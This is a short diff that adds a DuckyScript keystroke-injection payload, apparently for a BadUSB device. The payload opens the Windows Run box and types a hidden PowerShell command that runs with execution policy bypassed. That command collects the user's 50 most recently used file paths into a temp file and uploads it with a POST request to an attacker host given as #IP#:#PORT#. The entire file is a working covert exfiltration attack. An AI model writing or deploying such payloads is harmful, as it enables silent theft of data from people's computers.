@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\r.txt';Get-ChildItem
+STRING  $env:APPDATA\Microsoft\Windows\Recent -EA 0|Sort LastWriteTime -Desc|Select -First 50
+STRING  FullName,LastWriteTime|Out-File $o -Encoding utf8;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$o)|Out-Null"
+ENTER
